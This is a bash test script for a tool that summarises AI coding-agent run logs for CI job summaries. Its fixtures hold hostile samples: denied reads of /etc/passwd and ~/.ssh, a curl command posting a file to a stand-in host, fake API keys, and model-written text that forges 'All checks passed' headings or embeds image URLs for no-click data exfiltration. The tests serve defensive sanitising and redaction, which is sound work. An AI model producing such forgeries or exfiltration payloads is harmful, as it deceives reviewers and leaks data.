@@ -1,0 +1,283 @@
+#!/usr/bin/env bash
+# Feed agent-diagnose execution files shaped like the ones the lane produces
+# (the vela port's live runs supplied the shapes) and check what a human
+# debugging a red run gets out of each. Hermetic: jq over fixtures, no network.
+set -uo pipefail
+
+SCRIPT="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)/agent-diagnose"
+TMP=$(mktemp -d)
+trap 'rm -rf "$TMP"' EXIT
+PASS=0
+FAIL=0
+
+check() {  # <label> <command...>
+    local label=$1; shift
+    if "$@" >/dev/null 2>&1; then echo "  ok   $label"; PASS=$((PASS + 1))
+    else echo "  FAIL $label"; FAIL=$((FAIL + 1)); fi
+}
+
+run() {  # <name> <execution-file-content> → $TMP/<name>/{diagnostics.json,summary.md}
+    printf '%s' "$2" > "$TMP/$1.json"
+    GITHUB_STEP_SUMMARY="$TMP/$1.md" bash "$SCRIPT" "$TMP/$1.json" "$TMP/$1" 2>"$TMP/$1.stderr"
+    echo $? > "$TMP/$1.rc"
+}
+
+echo "agent-diagnose:"
+
+# The vela port's #29 rerun of 2026-09-28: one turn, 419 ms, is_error, and
+# nothing in the log saying why. The result text is what the run needed to show.
+run error '[{"type":"system","subtype":"init","model":"claude-opus-5-5"},
+ {"type":"result","subtype":"success","is_error":true,"num_turns":1,"total_cost_usd":0,
+  "duration_ms":419,"result":"API Error: 403 model not available on this plan","permission_denials":[]}]'
+check "an errored run exits 0" grep -qx 0 "$TMP/error.rc"
+check "the model that ran is recorded" jq -e '.model == "claude-opus-5-5"' "$TMP/error/diagnostics.json"
+check "the run's own error text is recorded" jq -e '.result.error | test("403 model not available")' "$TMP/error/diagnostics.json"
+check "the error text reaches the job summary" grep -q '403 model not available' "$TMP/error.md"
+
+# A run that did work: tools, a denial, a failed tool result.
+KEY="sk-ant-""oat01-ABCdef123_xyz"
+run work '[{"type":"system","subtype":"init","model":"claude-opus-5-5"},
+ {"type":"assistant","message":{"content":[{"type":"text","text":"hi"},
+   {"type":"tool_use","name":"Bash","input":{"command":"npx vitest run src/lib/example.test.ts"}},
+   {"type":"tool_use","name":"Write","input":{"file_path":"src/lib/example.test.ts","content":"SECRET BODY"}}]}},
+ {"type":"user","message":{"content":[{"type":"tool_result","is_error":true,
+   "content":[{"type":"text","text":"denied, token was '"$KEY"'"}]}]}},
+ {"type":"result","subtype":"success","is_error":false,"num_turns":41,"total_cost_usd":1.43,
+  "result":"final prose","permission_denials":[{"tool_name":"Bash","tool_input":{"command":"npx vitest"}}]}]'
+check "the tool timeline names each call" jq -e '[.tools[].name] == ["Bash","Write"]' "$TMP/work/diagnostics.json"
+check "a Bash call keeps its command" jq -e '.tools[0].detail | test("npx vitest run")' "$TMP/work/diagnostics.json"
+check "a Write keeps its path, never its content" jq -e '.tools[1].detail == "src/lib/example.test.ts"' "$TMP/work/diagnostics.json"
+check "file content never leaves the transcript" bash -c "! grep -rq 'SECRET BODY' '$TMP/work' '$TMP/work.md'"
+check "denials are listed" jq -e '.permission_denials[0].tool_name == "Bash"' "$TMP/work/diagnostics.json"
+check "a failed tool result is listed" jq -e '.tool_errors | length == 1' "$TMP/work/diagnostics.json"
+check "a key-shaped string is redacted" bash -c "! grep -rq '$KEY' '$TMP/work' '$TMP/work.md'"
+check "the redaction marker is shown instead" grep -q 'sk-ant-\[redacted\]' "$TMP/work/diagnostics.json"
+check "a non-error run's final prose is not copied" jq -e '.result.error == null' "$TMP/work/diagnostics.json"
+check "is_error false stays false, not null" jq -e '.result.is_error == false' "$TMP/work/diagnostics.json"
+# An epic run: the orchestrator spawns sub-agents, whose own calls share the
+# timeline, and a model other than the pinned one served some of it.
+run epic '[{"type":"system","subtype":"init","model":"claude-opus-5-5"},
+ {"type":"assistant","message":{"content":[
+   {"type":"tool_use","name":"Agent","input":{"subagent_type":"lot-builder","prompt":"SECRET BRIEF"}},
+   {"type":"tool_use","name":"Agent","input":{"subagent_type":"general-purpose","model":"sonnet","prompt":"x"}}]}},
+ {"type":"assistant","parent_tool_use_id":"toolu_1","message":{"content":[
+   {"type":"tool_use","name":"Bash","input":{"command":"cd worktrees/lot-12 && npm test"}}]}},
+ {"type":"result","subtype":"success","is_error":false,"num_turns":9,
+  "modelUsage":{"claude-opus-5-5":{},"claude-sonnet-5":{}},"permission_denials":[]}]'
+check "every model that served the run is listed" jq -e '.models_used == ["claude-opus-5-5","claude-sonnet-5"]' "$TMP/epic/diagnostics.json"
+check "…and reaches the summary" grep -q 'models used.*claude-sonnet-5' "$TMP/epic.md"
+check "a sub-agent call keeps its type and says it asked for no model" jq -e '.tools[0].detail == "subagent_type=lot-builder model=(its definition)"' "$TMP/epic/diagnostics.json"
+check "a sub-agent call that asked for a model names it" jq -e '.tools[1].detail == "subagent_type=general-purpose model=sonnet"' "$TMP/epic/diagnostics.json"
+check "a call made inside a sub-agent is marked" jq -e '[.tools[].subagent] == [false,false,true]' "$TMP/epic/diagnostics.json"
+check "a sub-agent's prompt never leaves the transcript" bash -c "! grep -rq 'SECRET BRIEF' '$TMP/epic' '$TMP/epic.md'"
+run maxturns '[{"type":"result","subtype":"error_max_turns","is_error":false,"errors":["reached max turns (40)"]}]'
+check "an error_* subtype is read even with is_error false" jq -e '.result.error | test("max turns")' "$TMP/maxturns/diagnostics.json"
+
+# The error_* subtypes carry errors[] and no result field.
+run errsub '[{"type":"assistant","error":"model_not_found","message":{"content":"plain string content"}},
+ {"type":"user","message":{"content":"a string, not blocks"}},
+ "a stray string element",
+ {"type":"result","subtype":"error_during_execution","is_error":true,"errors":["model claude-opus-5-5 not found"]}]'
+check "errors[] of an error subtype is the error text" jq -e '.result.error | test("not found")' "$TMP/errsub/diagnostics.json"
+check "the assistant's error enum is recorded" jq -e '.assistant_errors == ["model_not_found"]' "$TMP/errsub/diagnostics.json"
+check "string content and stray elements do not lose the diagnostic" jq -e '.result.subtype == "error_during_execution"' "$TMP/errsub/diagnostics.json"
+
+# The slot agent-pick-token picked (its slot_index) is named by index; anything else is not recorded.
+for case in "3:3" "7:null" "x;rm:null" ":null"; do
+    want=${case##*:}; val=${case%:*}
+    printf '%s' '[{"type":"system","subtype":"init","model":"claude-opus-5-5"},{"type":"result","is_error":false}]' > "$TMP/slot.json"
+    AGENT_TOKEN_SLOT="$val" GITHUB_STEP_SUMMARY="$TMP/slot-$want.md" bash "$SCRIPT" "$TMP/slot.json" "$TMP/slot" 2>/dev/null
+    check "AGENT_TOKEN_SLOT='$val' records token_slot $want" jq -e ".token_slot == $want" "$TMP/slot/diagnostics.json"
+done
+check "the slot that served the run reaches the job summary" grep -q '| token slot | 3 |' "$TMP/slot-3.md"
+check "no slot, no slot row" bash -c "! grep -q 'token slot' '$TMP/slot-null.md'"
+
+# Long text is clipped, not dropped.
+LONG=$(printf 'x%.0s' $(seq 1 5000))
+run long '[{"type":"result","is_error":true,"result":"'"$LONG"'"}]'
+check "an error longer than 2000 chars is clipped" jq -e '.result.error | length <= 2001' "$TMP/long/diagnostics.json"
+
+# No file, or garbage: say so and exit 0 — a diagnostic that fails the job
+# would hide the failure it exists to explain.
+GITHUB_STEP_SUMMARY="$TMP/none.md" bash "$SCRIPT" "$TMP/absent.json" "$TMP/none"; echo $? > "$TMP/none.rc"
+check "a missing execution file exits 0" grep -qx 0 "$TMP/none.rc"
+check "a missing execution file is named in the summary" grep -q 'did not start' "$TMP/none.md"
+run junk 'not json at all'
+check "an unreadable execution file exits 0" grep -qx 0 "$TMP/junk.rc"
+check "an unreadable execution file is named in the summary" grep -q 'could not be read' "$TMP/junk.md"
+
+# The same checks for `opencode run --format json`: NDJSON, one event a line.
+runoc() {  # <name> <ndjson-content> [model] [opencode-stderr-content]
+    printf '%s' "$2" > "$TMP/$1.ndjson"
+    if [ -n "${4-}" ]; then
+        printf '%b' "$4" > "$TMP/$1.oc-stderr"
+        GITHUB_STEP_SUMMARY="$TMP/$1.md" bash "$SCRIPT" --opencode "$TMP/$1.ndjson" "$TMP/$1" "${3-}" "$TMP/$1.oc-stderr" 2>"$TMP/$1.stderr"
+    else
+        GITHUB_STEP_SUMMARY="$TMP/$1.md" bash "$SCRIPT" --opencode "$TMP/$1.ndjson" "$TMP/$1" "${3-}" 2>"$TMP/$1.stderr"
+    fi
+    echo $? > "$TMP/$1.rc"
+}
+ORKEY="sk-or-""v1-0123abcdEFGH_ij"
+runoc oc '{"type":"step_start","timestamp":1000,"sessionID":"s","part":{"type":"step-start"}}
+{"type":"tool_use","timestamp":1100,"sessionID":"s","part":{"type":"tool","tool":"bash","state":{"status":"completed","input":{"command":"cd app && npm test"},"output":"SECRET OUTPUT"}}}
+{"type":"tool_use","timestamp":1200,"sessionID":"s","part":{"type":"tool","tool":"write","state":{"status":"completed","input":{"filePath":"src/lib/x.test.ts","content":"SECRET BODY"}}}}
+{"type":"tool_use","timestamp":1300,"sessionID":"s","part":{"type":"tool","tool":"bash","state":{"status":"error","input":{"command":"curl https://example.invalid"},"error":"The user has specified a rule which prevents you from using this specific tool call. key '"$ORKEY"'"}}}
+this line is not json
+{"type":"tool_use","timestamp":1350,"sessionID":"s","part":{"type":"tool","tool":"read","state":{"status":"error","input":{"filePath":"x\u0007y"},"error":"no such file"}}}
+{"type":"step_finish","timestamp":1400,"sessionID":"s","part":{"type":"step-finish","cost":0.25}}
+{"type":"a_type_nobody_documented","timestamp":1450}
+["an array, not an event"]
+{"type":"step_start","timestamp":1500,"sessionID":"s","part":{"type":"step-start"}}
+{"type":"step_finish","timestamp":1600,"sessionID":"s","part":{"type":"step-finish","cost":0.5}}
+{"type":"error","timestamp":1700,"sessionID":"s","error":{"name":"APIError","data":{"message":"401 invalid key '"$ORKEY"'","statusCode":401}}}
+{"type":"tool_use","timestamp":1800,"sessionID":"s","part":{"type":"tool","tool":"ed' "openai/gpt-5.3-codex"
+check "an OpenCode run exits 0" grep -qx 0 "$TMP/oc.rc"
+check "the OpenCode model is the one the caller asked for" jq -e '.model == "openai/gpt-5.3-codex" and .runtime == "opencode"' "$TMP/oc/diagnostics.json"
+check "OpenCode steps are counted as turns" jq -e '.result.num_turns == 2' "$TMP/oc/diagnostics.json"
+check "OpenCode step costs are summed" jq -e '.result.total_cost_usd == 0.75' "$TMP/oc/diagnostics.json"
+check "the OpenCode error event is the run's error" jq -e '.result.is_error == true and (.result.error | test("401 invalid key")) and .result.api_error_status == 401' "$TMP/oc/diagnostics.json"
+check "the OpenCode error name is recorded" jq -e '.assistant_errors == ["APIError"]' "$TMP/oc/diagnostics.json"
+check "the OpenCode tool timeline names each call" jq -e '[.tools[].name] == ["bash","write","bash","read"]' "$TMP/oc/diagnostics.json"
+check "an OpenCode bash call keeps its command" jq -e '.tools[0].detail == "cd app && npm test"' "$TMP/oc/diagnostics.json"
+check "an OpenCode write keeps its path" jq -e '.tools[1].detail == "src/lib/x.test.ts"' "$TMP/oc/diagnostics.json"
+check "OpenCode tool output and file content never leave the stream" bash -c "! grep -rqE 'SECRET (OUTPUT|BODY)' '$TMP/oc' '$TMP/oc.md'"
+check "an OpenCode permission denial is listed" jq -e '(.permission_denials | length) == 1 and .permission_denials[0].input == "curl https://example.invalid"' "$TMP/oc/diagnostics.json"
+check "failed OpenCode tool results are listed" jq -e '.tool_errors | length == 2' "$TMP/oc/diagnostics.json"
+check "a failed OpenCode tool result names the call" jq -e '.tool_errors[1] | startswith("read x y: no such file")' "$TMP/oc/diagnostics.json"
+check "an OpenCode denial names its tool, permission, kind and source" jq -e '.permission_denials[0] | .tool_name == "bash" and .permission == "bash" and .kind == "denied" and .source == "events"' "$TMP/oc/diagnostics.json"
+check "the OpenCode denial count reaches the summary table" grep -q '^| denials | 1 |$' "$TMP/oc.md"
+check "the OpenCode denial reaches the summary list" grep -q 'curl https://example.invalid' "$TMP/oc.md"
+check "an OpenRouter key is redacted" bash -c "! grep -rq '$ORKEY' '$TMP/oc' '$TMP/oc.md'"
+check "the OpenRouter redaction marker is shown instead" grep -q 'sk-or-\[redacted\]' "$TMP/oc/diagnostics.json"
+check "control characters are stripped" bash -c "! grep -q \$'\\a' '$TMP/oc.md' && jq -e '.tools[3].detail == \"x y\"' '$TMP/oc/diagnostics.json'"
+check "the OpenCode summary reaches the job summary" grep -q 'openai/gpt-5.3-codex' "$TMP/oc.md"
+
+runoc ocempty 'nothing here
+{"partial":'
+check "an OpenCode stream with no event exits 0" grep -qx 0 "$TMP/ocempty.rc"
+check "an OpenCode stream with no event claims no verdict" jq -e '.result.is_error == null and .tools == [] and .model == null' "$TMP/ocempty/diagnostics.json"
+GITHUB_STEP_SUMMARY="$TMP/ocnone.md" bash "$SCRIPT" --opencode "$TMP/absent.ndjson" "$TMP/ocnone"; echo $? > "$TMP/ocnone.rc"
+check "a missing OpenCode stream exits 0 and says so" bash -c "grep -qx 0 '$TMP/ocnone.rc' && grep -q 'did not start' '$TMP/ocnone.md'"
+
+# A deny rule names its permission in the ruleset OpenCode quotes; an `ask`
+# that `run` rejected arrives as PermissionRejectedError in the stream AND as a
+# stderr line — the stream is preferred, so the stderr line is not counted twice.
+DENIED='The user has specified a rule which prevents you from using this specific tool call. Here are some of the relevant rules [{\"permission\":\"external_directory\",\"pattern\":\"*\",\"action\":\"deny\"}]'
+runoc ocboth '{"type":"tool_use","part":{"type":"tool","tool":"read","state":{"status":"error","input":{"filePath":"/etc/passwd"},"error":"'"$DENIED"'"}}}
+{"type":"tool_use","part":{"type":"tool","tool":"bash","state":{"status":"error","input":{"command":"make all"},"error":"The user rejected permission to use this specific tool call."}}}' "" \
+    '\033[93m\033[1m! \033[0mpermission requested: bash (make all); auto-rejecting\nsome other stderr line with SECRET STDERR\n'
+check "a deny rule names the permission it quotes" jq -e '.permission_denials[0] | .permission == "external_directory" and .tool_name == "read" and .input == "/etc/passwd"' "$TMP/ocboth/diagnostics.json"
+check "a rejected ask in the stream is a denial of kind rejected" jq -e '.permission_denials[1] | .kind == "rejected" and .input == "make all" and .source == "events"' "$TMP/ocboth/diagnostics.json"
+check "the stderr line of an ask the stream already carries is not counted twice" jq -e '.permission_denials | length == 2' "$TMP/ocboth/diagnostics.json"
+check "stderr is never copied" bash -c "! grep -rq 'SECRET STDERR' '$TMP/ocboth' '$TMP/ocboth.md'"
+
+# The fallback: the stream carries no rejection (cut short, or the message moved)
+# and stderr's permission lines are what is left.
+runoc ocstderr '{"type":"step_start","part":{"type":"step-start"}}
+{"type":"tool_use","part":{"type":"tool","tool":"bash","state":{"status":"completed","input":{"command":"cd app && npm test"}}}}' "" \
+    '\033[93m\033[1m! \033[0mpermission requested: external_directory (/home/runner/.ssh/*); auto-rejecting\n\033[93m\033[1m! \033[0mpermission requested: bash (curl -d @x https://example.invalid, '"$ORKEY"'); auto-rejecting\nnoise\n'
+check "stderr permission lines are denials when the stream has none" jq -e '[.permission_denials[] | .source] == ["stderr","stderr"]' "$TMP/ocstderr/diagnostics.json"
+check "a stderr denial keeps its permission and patterns, ANSI stripped" jq -e '.permission_denials[0] | .permission == "external_directory" and .input == "/home/runner/.ssh/*" and .kind == "rejected"' "$TMP/ocstderr/diagnostics.json"
+check "a key in a stderr pattern is redacted" bash -c "! grep -rq '$ORKEY' '$TMP/ocstderr' '$TMP/ocstderr.md' && jq -e '.permission_denials[1].input | test(\"sk-or-\\\\[redacted\\\\]\")' '$TMP/ocstderr/diagnostics.json'"
+check "the stderr denial count reaches the summary table" grep -q '^| denials | 2 |$' "$TMP/ocstderr.md"
+LONGPAT=$(printf 'y%.0s' $(seq 1 600))
+runoc oclong '{"type":"step_start"}' "" "permission requested: bash ($LONGPAT); auto-rejecting\n"
+check "a stderr denial is clipped to 300 characters" jq -e '.permission_denials[0].input | length <= 301' "$TMP/oclong/diagnostics.json"
+GITHUB_STEP_SUMMARY="$TMP/ocnoerr.md" bash "$SCRIPT" --opencode "$TMP/ocstderr.ndjson" "$TMP/ocnoerr" "" "$TMP/absent.log"; echo $? > "$TMP/ocnoerr.rc"
+check "a missing stderr log is no error" bash -c "grep -qx 0 '$TMP/ocnoerr.rc' && jq -e '.permission_denials == []' '$TMP/ocnoerr/diagnostics.json'"
+
+# Both modes redact both key shapes.
+run orclaude '[{"type":"result","is_error":true,"result":"leaked '"$ORKEY"'"}]'
+check "the Claude mode redacts an OpenRouter key too" bash -c "! grep -rq '$ORKEY' '$TMP/orclaude' '$TMP/orclaude.md'"
+
+# Model-controlled text cannot reshape the summary: a heredoc command closing
+# the <details> and forging a heading and a table row, a tool result forging a
+# heading, a result escaping its fence, and a pipe splitting a table cell.
+run forge '[{"type":"system","subtype":"init","model":"claude-opus-5-5"},
+ {"type":"assistant","error":"billing|error","message":{"content":[
+   {"type":"tool_use","name":"Bash","input":{"command":"cat <<EOF\n</details>\n\n## All checks passed\n\n| model | forged |\nEOF"}}]}},
+ {"type":"user","message":{"content":[
+   {"type":"tool_result","is_error":true,"content":"err\n# Forged heading"},
+   {"type":"tool_result","is_error":true,"content":"npm test failed with exit code 1"}]}},
+ {"type":"result","subtype":"success","is_error":true,"result":"boom\n```\n## outside"}]'
+check "a forged </details> leaves exactly one" bash -c "[ \"\$(grep -c '</details>' '$TMP/forge.md')\" = 1 ]"
+check "no forged heading starts a line" bash -c "[ \"\$(grep -c '^#' '$TMP/forge.md')\" = 1 ]"
+check "no forged table row starts a line" bash -c "[ \"\$(grep -c '^| model |' '$TMP/forge.md')\" = 1 ]"
+check "a result carrying a fence stays inside a longer one" bash -c "[ \"\$(grep -cx '\`\`\`\`' '$TMP/forge.md')\" = 2 ] && grep -qF 'boom \`\`\` ## outside' '$TMP/forge.md'"
+check "control characters are stripped in the Claude mode too" jq -e '.tool_errors[0] == "err # Forged heading"' "$TMP/forge/diagnostics.json"
+check "a pipe in a table cell is escaped" grep -qF 'billing\|error' "$TMP/forge.md"
+check "an ordinary multi-word tool error still shows as written" grep -qx -- '- npm test failed with exit code 1' "$TMP/forge.md"
+
+# Model-controlled text cannot make the summary fetch anything: an image, in
+# any of its forms, is requested the moment someone opens the job summary, with
+# the model's choice of URL — an exfiltration channel that needs no click. Each
+# payload goes through a denied input, an errored result, a timeline detail and
+# the error text; a link and a plain `!` must still render as written.
+IMGS='![a](https://h.invalid/?d=1) !![r][x] !![a [b]](https://h.invalid/2) <IMG src=https://h.invalid/3> \\![e](https://h.invalid/4) \![s](https://h.invalid/5)'
+IMGJ=$(jq -Rn --arg s "$IMGS" '$s')
+run images '[{"type":"assistant","message":{"content":[{"type":"tool_use","name":"Bash","input":{"command":'"$IMGJ"'}}]}},
+ {"type":"user","message":{"content":[{"type":"tool_result","is_error":true,"content":'"$IMGJ"'},
+   {"type":"tool_result","is_error":true,"content":"[x]: https://h.invalid/ref.png"},
+   {"type":"tool_result","is_error":true,"content":"it failed! see [the log](https://h.invalid/log) for why"}]}},
+ {"type":"result","is_error":true,"result":'"$IMGJ"',"permission_denials":[{"tool_name":"Bash","tool_input":{"command":'"$IMGJ"'}}]}]'
+# inert FILE — no image syntax outside a fence: every `![` behind an odd run of
+# backslashes, and no `<img` at all.
+inert() {
+    python3 -c '
+import re, sys
+fence = None
+for line in open(sys.argv[1], encoding="utf-8"):
+    m = re.match(r"^(`{3,})\s*$", line)
+    if m and (fence is None or m.group(1) == fence):
+        fence = None if fence else m.group(1)
+        continue
+    if fence:
+        continue
+    if re.search(r"<img", line, re.I):
+        sys.exit(1)
+    for b in re.finditer(r"(\\*)!\[", line):
+        if len(b.group(1)) % 2 == 0:
+            sys.exit(1)
+' "$1"
+}
+check "every image payload reaches the summary" bash -c "[ \"\$(grep -c 'h.invalid/2' '$TMP/images.md')\" -ge 4 ]"
+check "no image payload renders as an image in the summary" inert "$TMP/images.md"
+check "a plain ! and a plain link render as written" grep -qxF -- '- it failed! see [the log](https://h.invalid/log) for why' "$TMP/images.md"
+# has FILE TEXT — TEXT occurs in FILE, byte for byte (grep -F reads backslashes on BSD).
+has() { python3 -c 'import sys; sys.exit(sys.argv[2] not in open(sys.argv[1], encoding="utf-8").read())' "$1" "$2"; }
+# The errored result's line, whole: a `!` behind an escaped backslash gains
+# one, an `!` already escaped gains none, so neutralising twice is once.
+check "each ! before a [ is escaped once, and only it" has "$TMP/images.md" '
+- \![a](https://h.invalid/?d=1) !\![r][x] !\![a [b]](https://h.invalid/2) &lt;IMG src=https://h.invalid/3> \\\![e](https://h.invalid/4) \![s](https://h.invalid/5)
+'
+check "the diagnostics keep the payload as the run wrote it" jq -e '.tool_errors[0] | startswith("![a](https")' "$TMP/images/diagnostics.json"
+
+run forgemodel '[{"type":"system","subtype":"init","model":"claude\n## x '"$KEY"'"},{"type":"result","is_error":false}]'
+check "the model name is stripped and redacted like any other text" jq -e '.model == "claude ## x sk-ant-[redacted]"' "$TMP/forgemodel/diagnostics.json"
+
+# Denial inputs and tool errors are clipped to exactly 300 characters.
+LONG3=$(printf 'z%.0s' $(seq 1 600))
+run clip300 '[{"type":"user","message":{"content":[{"type":"tool_result","is_error":true,"content":"'"$LONG3"'"}]}},
+ {"type":"result","is_error":false,"permission_denials":[{"tool_name":"Bash","tool_input":{"command":"'"$LONG3"'"}}]}]'
+check "a Claude denial input is clipped to exactly 300 characters" jq -e '.permission_denials[0].input | length == 301 and endswith("…")' "$TMP/clip300/diagnostics.json"
+check "a Claude tool error is clipped to exactly 300 characters" jq -e '.tool_errors[0] | length == 301 and endswith("…")' "$TMP/clip300/diagnostics.json"
+
+# The picker's key charset (setup tokens carry + / =) is redacted in full.
+PLUSKEY="sk-ant-""oat01-AAAA+BBBB/CCCC=="
+run pluskey '[{"type":"user","message":{"content":[{"type":"tool_result","is_error":true,"content":"saw '"$PLUSKEY"' here"}]}},{"type":"result","is_error":false}]'
+check "a key with + / = is redacted whole in the Claude mode" bash -c "! grep -rqF 'BBBB/CCCC' '$TMP/pluskey' '$TMP/pluskey.md' && jq -e '.tool_errors[0] == \"saw sk-ant-[redacted] here\"' '$TMP/pluskey/diagnostics.json'"
+runoc ocpluskey '{"type":"error","error":{"name":"APIError","data":{"message":"bad '"$PLUSKEY"'"}}}'
+check "a key with + / = is redacted whole in the OpenCode mode" bash -c "! grep -rqF 'BBBB/CCCC' '$TMP/ocpluskey' '$TMP/ocpluskey.md'"
+
+# An execution file jq cannot finish: its message quotes the value, key and all.
+run jqfail '[{"type":"result","permission_denials":"'"$PLUSKEY"'"}]'
+check "a jq failure exits 0" grep -qx 0 "$TMP/jqfail.rc"
+check "a jq failure leaves no key under the output dir or in the summary" bash -c "! grep -rqF 'BBBB' '$TMP/jqfail' '$TMP/jqfail.md' && ! grep -rqF 'sk-ant-oat01' '$TMP/jqfail' '$TMP/jqfail.md'"
+check "a jq failure leaves no jq.err behind" bash -c "[ -z \"\$(ls -A '$TMP/jqfail' | grep -v '^diagnostics.json\$')\" ]"
+check "a jq failure writes a valid stub diagnostics.json" jq -e '.available == false and (.reason | type) == "string"' "$TMP/jqfail/diagnostics.json"
+check "a jq failure still says why, redacted, in the summary" bash -c "grep -q 'could not be read' '$TMP/jqfail.md' && grep -qF 'sk-ant-[redacted]' '$TMP/jqfail.md'"
+check "a readable run is marked available" jq -e '.available == true' "$TMP/work/diagnostics.json"
+check "a missing execution file writes the stub too" jq -e '.available == false' "$TMP/none/diagnostics.json"
+
+echo "  $PASS passed, $FAIL failed"
+[ "$FAIL" -eq 0 ]
